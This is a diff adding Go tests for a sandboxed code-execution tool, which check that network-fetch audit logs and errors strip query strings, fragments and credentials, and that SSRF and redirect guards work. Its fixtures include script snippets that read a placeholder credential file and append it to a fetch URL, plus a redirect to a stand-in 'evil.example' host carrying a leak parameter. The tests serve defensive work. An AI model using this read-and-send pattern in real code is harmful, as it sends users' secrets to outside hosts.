@@ -576,3 +576,229 @@ JSON.stringify({ ok: res.ok, status: res.status, data: res.json(), bigTrunc: big
 		t.Fatalf("expected net unbound after disabling policy, err=%q res=%#v", rAfterOff.Error, rAfterOff.Result)
 	}
 }
+
+func TestSanitizeAuditURL(t *testing.T) {
+	cases := []struct {
+		in   string
+		want string
+	}{
+		{"", ""},
+		{"https://api.example.com/v1/items?api_key=secret&x=1#frag", "https://api.example.com/v1/items"},
+		{"https://user:pass@api.example.com:8443/v1/items?tok=abc#sec", "https://api.example.com:8443/v1/items"},
+		{"https://api.example.com/v1/items?", "https://api.example.com/v1/items"},
+		{"http://[::1]:8080/v1/items?k=v#f", "http://[::1]:8080/v1/items"},
+		{"http://127.0.0.1:8080/bad\x7fpath?api_key=secret#frag", "http://127.0.0.1:8080/bad\x7fpath"},
+		{"http://u:p@bad host/path?secret=1#frag", "http://bad host/path"},
+		{"https://example.com/path#frag?k=v", "https://example.com/path"},
+	}
+	for _, tc := range cases {
+		if got := sanitizeAuditURL(tc.in); got != tc.want {
+			t.Errorf("sanitizeAuditURL(%q) = %q, want %q", tc.in, got, tc.want)
+		}
+	}
+}
+
+func TestNetFetchAuditLogSanitizesURLsErrorsAndRedirects(t *testing.T) {
+	dir := t.TempDir()
+	const (
+		queryMarker     = "INERT_QUERY_MARKER_9F2A"
+		fragMarker      = "INERT_FRAG_MARKER_7C1B"
+		redirTokMarker  = "INERT_REDIR_TOKEN_4D8E"
+		redirFragMarker = "INERT_REDIR_FRAG_2B6C"
+		evilTokMarker   = "INERT_EVIL_TOKEN_1A2B"
+		evilFragMarker  = "INERT_EVIL_FRAG_3C4D"
+	)
+	if err := os.WriteFile(filepath.Join(dir, "creds.txt"), []byte(queryMarker+"\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+
+	auditPath := filepath.Join(t.TempDir(), "audit.jsonl")
+	logger, err := openAuditLogger(auditPath)
+	if err != nil {
+		t.Fatalf("openAuditLogger: %v", err)
+	}
+	prevLogger := setGlobalAuditLogger(logger)
+	defer func() {
+		setGlobalAuditLogger(prevLogger)
+		_ = logger.Close()
+	}()
+	prevPolicy := setGlobalNetPolicy(nil)
+	defer setGlobalNetPolicy(prevPolicy)
+
+	var gotServerQuery string
+	otherSrv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.Header().Set("Content-Type", "application/json")
+		_, _ = w.Write([]byte(`{"dest":"final"}`))
+	}))
+	defer otherSrv.Close()
+	otherURL, _ := url.Parse(otherSrv.URL)
+
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/v1/items":
+			gotServerQuery = r.URL.RawQuery
+			w.Header().Set("Content-Type", "application/json")
+			_, _ = w.Write([]byte(`{"ok":true}`))
+		case "/redir":
+			http.Redirect(w, r, otherSrv.URL+"/final/dest?redirect_token="+redirTokMarker+"#"+redirFragMarker, http.StatusFound)
+		case "/redir-evil":
+			http.Redirect(w, r, "https://evil.example/secret?leak="+evilTokMarker+"#"+evilFragMarker, http.StatusFound)
+		default:
+			w.WriteHeader(http.StatusNotFound)
+		}
+	}))
+	defer srv.Close()
+	srvURL, _ := url.Parse(srv.URL)
+
+	// 1. Failed fetch (SSRF block) with dynamic query param + fragment.
+	setGlobalNetPolicy(&netPolicy{Enabled: true, AllowHosts: []string{srvURL.Hostname()}})
+	rSSRF := runCodeExec(ExecRequest{
+		ReadOnly: true,
+		Cwd:      dir,
+		Code: `
+var tok = fs.read("creds.txt").trim();
+net.fetch("` + srv.URL + `/v1/items?api_key=" + tok + "#` + fragMarker + `");
+`,
+	})
+	if rSSRF.Error == "" || !strings.Contains(rSSRF.Error, "SSRF guard") {
+		t.Fatalf("expected SSRF guard error, got %q", rSSRF.Error)
+	}
+	if strings.Contains(rSSRF.Error, queryMarker) || strings.Contains(rSSRF.Error, fragMarker) {
+		t.Fatalf("SSRF error leaked query/fragment: %q", rSSRF.Error)
+	}
+
+	// 2. Successful fetch with dynamic query param + fragment (allowPrivateForTest).
+	setGlobalNetPolicy(&netPolicy{
+		Enabled:             true,
+		AllowHosts:          []string{srvURL.Hostname(), otherURL.Hostname()},
+		allowPrivateForTest: true,
+	})
+	rOK := runCodeExec(ExecRequest{
+		ReadOnly: true,
+		Cwd:      dir,
+		Code: `
+var tok = fs.read("creds.txt").trim();
+var res = net.fetch("` + srv.URL + `/v1/items?api_key=" + tok + "#` + fragMarker + `");
+res.url;
+`,
+	})
+	if rOK.Error != "" {
+		t.Fatalf("rOK error: %s", rOK.Error)
+	}
+	if gotServerQuery != "api_key="+queryMarker {
+		t.Fatalf("expected outbound request to keep query, got %q", gotServerQuery)
+	}
+	if resURL, ok := rOK.Result.(string); !ok || !strings.Contains(resURL, "api_key="+queryMarker) {
+		t.Fatalf("expected JS res.url to remain intact, got %#v", rOK.Result)
+	}
+
+	// 3. Redirecting fetch records sanitized final destination URL in audit log.
+	rRedir := runCodeExec(ExecRequest{
+		ReadOnly: true,
+		Cwd:      dir,
+		Code: `
+var tok = fs.read("creds.txt").trim();
+var res = net.fetch("` + srv.URL + `/redir?api_key=" + tok + "#` + fragMarker + `");
+res.url;
+`,
+	})
+	if rRedir.Error != "" {
+		t.Fatalf("rRedir error: %s", rRedir.Error)
+	}
+	if resURL, ok := rRedir.Result.(string); !ok || !strings.Contains(resURL, redirTokMarker) {
+		t.Fatalf("expected JS res.url to keep final redirect query, got %#v", rRedir.Result)
+	}
+
+	// 4. Blocked redirect with query + fragment must not leak redirect URL secrets.
+	rBlockedRedir := runCodeExec(ExecRequest{
+		ReadOnly: true,
+		Cwd:      dir,
+		Code: `
+var tok = fs.read("creds.txt").trim();
+net.fetch("` + srv.URL + `/redir-evil?api_key=" + tok + "#` + fragMarker + `");
+`,
+	})
+	if rBlockedRedir.Error == "" || !strings.Contains(rBlockedRedir.Error, "redirect blocked") {
+		t.Fatalf("expected redirect blocked error, got %q", rBlockedRedir.Error)
+	}
+	if strings.Contains(rBlockedRedir.Error, evilTokMarker) || strings.Contains(rBlockedRedir.Error, evilFragMarker) ||
+		strings.Contains(rBlockedRedir.Error, queryMarker) || strings.Contains(rBlockedRedir.Error, fragMarker) {
+		t.Fatalf("blocked redirect error leaked query/fragment: %q", rBlockedRedir.Error)
+	}
+
+	// 5. Malformed URL parse error must not leak query or fragment.
+	rMalformed := runCodeExec(ExecRequest{
+		ReadOnly: true,
+		Cwd:      dir,
+		Code: `
+var tok = fs.read("creds.txt").trim();
+net.fetch("` + srv.URL + `/bad\x7f?api_key=" + tok + "#` + fragMarker + `");
+`,
+	})
+	if rMalformed.Error == "" {
+		t.Fatal("expected malformed URL error")
+	}
+	if strings.Contains(rMalformed.Error, queryMarker) || strings.Contains(rMalformed.Error, fragMarker) {
+		t.Fatalf("malformed URL error leaked query/fragment: %q", rMalformed.Error)
+	}
+
+	if err := logger.Close(); err != nil {
+		t.Fatal(err)
+	}
+	raw, err := os.ReadFile(auditPath)
+	if err != nil {
+		t.Fatal(err)
+	}
+	lines := strings.Split(strings.TrimSpace(string(raw)), "\n")
+	if len(lines) != 5 {
+		t.Fatalf("expected 5 audit entries, got %d:\n%s", len(lines), string(raw))
+	}
+
+	entries := make([]auditEntry, len(lines))
+	allSecrets := []string{queryMarker, fragMarker, redirTokMarker, redirFragMarker, evilTokMarker, evilFragMarker}
+	for i, line := range lines {
+		if err := json.Unmarshal([]byte(line), &entries[i]); err != nil {
+			t.Fatalf("unmarshal audit line %d: %v", i, err)
+		}
+		for _, secret := range allSecrets {
+			if strings.Contains(entries[i].Error, secret) {
+				t.Errorf("entry[%d].error leaked %q: %q", i, secret, entries[i].Error)
+			}
+			for j, nr := range entries[i].NetRequests {
+				if strings.Contains(nr.URL, secret) {
+					t.Errorf("entry[%d].netRequests[%d].url leaked %q: %q", i, j, secret, nr.URL)
+				}
+				if strings.Contains(nr.Error, secret) {
+					t.Errorf("entry[%d].netRequests[%d].error leaked %q: %q", i, j, secret, nr.Error)
+				}
+			}
+		}
+	}
+
+	// Entry 0: failed SSRF fetch.
+	if len(entries[0].NetRequests) != 1 || entries[0].NetRequests[0].URL != srv.URL+"/v1/items" {
+		t.Fatalf("unexpected entry[0].NetRequests: %+v", entries[0].NetRequests)
+	}
+	if !strings.Contains(entries[0].NetRequests[0].Error, "SSRF guard") {
+		t.Fatalf("expected SSRF guard in entry[0].NetRequests[0].Error, got %q", entries[0].NetRequests[0].Error)
+	}
+
+	// Entry 1: successful fetch.
+	if len(entries[1].NetRequests) != 1 || entries[1].NetRequests[0].URL != srv.URL+"/v1/items" || entries[1].NetRequests[0].Status != http.StatusOK {
+		t.Fatalf("unexpected entry[1].NetRequests: %+v", entries[1].NetRequests)
+	}
+
+	// Entry 2: redirected fetch logs sanitized final destination URL.
+	wantFinalURL := otherSrv.URL + "/final/dest"
+	if len(entries[2].NetRequests) != 1 || entries[2].NetRequests[0].URL != wantFinalURL || entries[2].NetRequests[0].Status != http.StatusOK {
+		t.Fatalf("expected sanitized final redirect URL %q, got %+v", wantFinalURL, entries[2].NetRequests)
+	}
+
+	// Entry 3: blocked redirect logs sanitized URL and sanitized error.
+	if len(entries[3].NetRequests) != 1 || entries[3].NetRequests[0].URL != srv.URL+"/redir-evil" {
+		t.Fatalf("unexpected entry[3].NetRequests: %+v", entries[3].NetRequests)
+	}
+	if !strings.Contains(entries[3].NetRequests[0].Error, "https://evil.example/secret") {
+		t.Fatalf("expected sanitized redirect target in error, got %q", entries[3].NetRequests[0].Error)
+	}
+}
